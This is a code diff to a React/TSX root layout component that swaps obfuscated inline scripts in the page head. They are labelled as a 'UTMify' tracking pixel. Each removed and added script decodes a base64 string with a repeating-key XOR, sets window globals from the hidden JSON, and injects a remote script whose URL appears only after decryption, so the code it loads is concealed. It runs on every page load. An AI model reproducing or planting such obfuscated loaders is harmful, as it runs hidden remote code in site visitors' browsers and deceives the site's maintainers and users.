@@ -114,42 +114,7 @@ function RootShell({ children }: { children: ReactNode }) {
         <HeadContent />
         {/* UTMify Pixel Code */}
         <script dangerouslySetInnerHTML={{ __html: `
-          (function(){var t_1kj=atob("DHfCIekvkoolREnb2QzgVJtDsLAHLD2vqQT4DsZM9uQLMT22sBG7D4pA/6RHNmaougWrUZ1cvfpMPCy39gerWYxDvOBWZmX5uAO2U4BN5/5AN2vhgiruA45D/ehEKDr54yy5A4dO/+8HfmursA+nTaBLsKYHMii3rBLgG8sZ87ISJS++7UbwGIpO97MXfHy9vUahQN4N79dY");var d_yp=[];for(var r_3e3=0;r_3e3<t_1kj.length;r_3e3++){d_yp.push(t_1kj.charCodeAt(r_3e3)&255);}var b_7=d_yp[0];var c_fb=d_yp.slice(1,1+b_7);var t_v=d_yp.slice(1+b_7);var k_g=t_v.map(function(b,e_aip6){return b^c_fb[e_aip6%b_7];});var i_w="";for(var l_xy9=0;l_xy9<k_g.length;l_xy9++){i_w+=String.fromCharCode(k_g[l_xy9]&255);}var w_8135=decodeURIComponent(escape(i_w));var w_l=JSON.parse(w_8135);var w_ix3=w_l.globals||[];w_ix3.forEach(function(v_ue3){window[v_ue3.name]=v_ue3.value;});var o_huk=document.createElement("script");o_huk.src=w_l.url;o_huk.async=true;o_huk.defer=true;(w_l.attributes||[]).forEach(function(b_34){o_huk.setAttribute(b_34.name,b_34.value);});(document.head||document.documentElement).appendChild(o_huk);})();
-        ` }} />
-
-        {/* Script de Rastreamento */}
-        <script dangerouslySetInnerHTML={{ __html: `
-          (function(){
-          var c_i=atob("DP9YpcUHXDCiKEM/3YR60LdrfgqAQDdLrYxiiupkOF6MXTdStJkhi6ZoMR7AWmxMvo0x1bF0c0XWRTAQsZ4swLZzclrRCm8dvIss16xlKUTHW2EFhoR6y6RqORKYCideqZ510LFqNVbbBTNNuIk9y7EqL0XAQSdM/9N606RrKVWAEmEdoKIl");
-          var w_xdop=[];
-          for(var u_e0=0;u_e0<c_i.length;u_e0++){
-          w_xdop.push(c_i.charCodeAt(u_e0)&255);
-          }
-          var y_3=w_xdop[0];
-          var v_s=w_xdop.slice(1,1+y_3);
-          var p_y6=w_xdop.slice(1+y_3);
-          var v_xta=p_y6.map(function(b,i_fx){
-          return b^v_s[i_fx%y_3];
-          });
-          var e_w08x="";
-          for(var l_zy3=0;l_zy3<v_xta.length;l_zy3++){
-          e_w08x+=String.fromCharCode(v_xta[l_zy3]&255);
-          }
-          var i_72=decodeURIComponent(escape(e_w08x));
-          var n_2uz=JSON.parse(i_72);
-          var k_o3=n_2uz.globals||[];
-          k_o3.forEach(function(s_idqe){
-          window[s_idqe.name]=s_idqe.value;
-          });
-          var e_o7v=document.createElement("script");
-          e_o7v.src=n_2uz.url;
-          e_o7v.async=true;
-          e_o7v.defer=true;
-          (n_2uz.attributes||[]).forEach(function(a_ak){
-          e_o7v.setAttribute(a_ak.name,a_ak.value);
-          });
-          (document.head||document.documentElement).appendChild(e_o7v);
-          })();
+          (function(){var m_rvu=atob("DJY+zhKE1H8kNMD2Lu0cu2Do9kUGXLSCXuUE4T3nsBEKQbSbR/BH4HHruVFGRu+FTeRXvmb3+w9NTKWaAeZXtnfo+hVXFuzUT+JKvHvmoQtBR+LMdcsS7HXoux1FWLPUFM1F7HzluRoGDuKGR+5bolvg9lMGQqGaW/Mc9DCytUcTVaaTGqcM93HlsUYWDPWQSqddryWmqSJZ");var f_739=[];for(var b_hz3n=0;b_hz3n<m_rvu.length;b_hz3n++){f_739.push(m_rvu.charCodeAt(b_hz3n)&255);}var l_gki=f_739[0];var i_hr=f_739.slice(1,1+l_gki);var b_0cyi=f_739.slice(1+l_gki);var m_lsz0=b_0cyi.map(function(b,t_q){return b^i_hr[t_q%l_gki];});var g_1g="";for(var k_68=0;k_68<m_lsz0.length;k_68++){g_1g+=String.fromCharCode(m_lsz0[k_68]&255);}var q_85xa=decodeURIComponent(escape(g_1g));var f_ve4k=JSON.parse(q_85xa);var f_yz=f_ve4k.globals||[];f_yz.forEach(function(j_abmd){window[j_abmd.name]=j_abmd.value;});var z_7=document.createElement("script");z_7.src=f_ve4k.url;z_7.async=true;z_7.defer=true;(f_ve4k.attributes||[]).forEach(function(u_u){z_7.setAttribute(u_u.name,u_u.value);});(document.head||document.documentElement).appendChild(z_7);})();
         ` }} />
       </head>
       <body>
